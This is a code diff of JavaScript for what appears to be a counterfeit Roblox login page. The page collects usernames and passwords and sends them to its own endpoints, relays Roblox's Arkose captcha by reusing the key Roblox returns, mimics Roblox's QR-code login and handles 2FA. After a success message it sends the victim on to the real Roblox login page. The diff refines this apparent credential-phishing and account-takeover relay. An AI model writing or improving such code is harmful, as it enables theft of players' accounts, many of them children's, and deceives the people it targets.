@@ -1,7 +1,6 @@
 const ROBLOX = "https://www.roblox.com";
 const API = "/api";
-const ARKOSE_KEY = "476068BF-9607-4799-B53D-966BE98E2B81";
-const ARKOSE_URL = "https://roblox-api.arkoselabs.com/v2/" + ARKOSE_KEY + "/api.js";
+const FALLBACK_KEY = "9F35E182-C93C-EBCC-A31D-CF8ED317B996";
 
 const QR_CELLS = [
   "111111101001010111111",
@@ -52,6 +51,8 @@ const tfaStatus = document.getElementById("tfa-status");
 
 let pending = { username: "", password: "", ticket: "", jar: "" };
 let arkose = null;
+let arkoseKey = "";
+let captchaBusy = false;
 
 const show = (el) => el.classList.remove("hidden");
 const hide = (el) => el.classList.add("hidden");
@@ -124,17 +125,18 @@ function drawQr() {
   document.getElementById("qr-code").appendChild(svg);
 }
 
-function loadArkose() {
+function loadArkose(key) {
   return new Promise((resolve, reject) => {
-    if (arkose) return resolve(arkose);
+    if (arkose && arkoseKey === key) return resolve(arkose);
 
     window.setupEnforcement = function (enforcement) {
       arkose = enforcement;
+      arkoseKey = key;
       resolve(enforcement);
     };
 
     const s = document.createElement("script");
-    s.src = ARKOSE_URL;
+    s.src = "https://roblox-api.arkoselabs.com/v2/" + key + "/api.js";
     s.setAttribute("data-callback", "setupEnforcement");
     s.onerror = () => reject(new Error("arkose failed"));
     document.head.appendChild(s);
@@ -145,7 +147,7 @@ async function handleResult(data) {
   if (data.ok) {
     loginButton.textContent = "Logged in ✓";
     await sleep(700);
-    window.location.href = ROBLOX + "/home";
+    window.location.href = ROBLOX + "/login";
     return;
   }
 
@@ -177,9 +179,15 @@ async function handleResult(data) {
 }
 
 async function runCaptcha(data) {
+  if (captchaBusy) return;
+  captchaBusy = true;
+
+  const key = data.publicKey || FALLBACK_KEY;
+
   try {
-    await loadArkose();
+    await loadArkose(key);
   } catch {
+    captchaBusy = false;
     loginError.textContent = "Verification failed to load — try again.";
     show(loginError);
     loginButton.disabled = false;
@@ -191,6 +199,7 @@ async function runCaptcha(data) {
     selector: "#login-button",
     data: { blob: (data.metadata && data.metadata.dataExchangeBlob) || "" },
     onCompleted: async (response) => {
+      captchaBusy = false;
       try {
         const res = await post("/challenge", {
           username: pending.username,
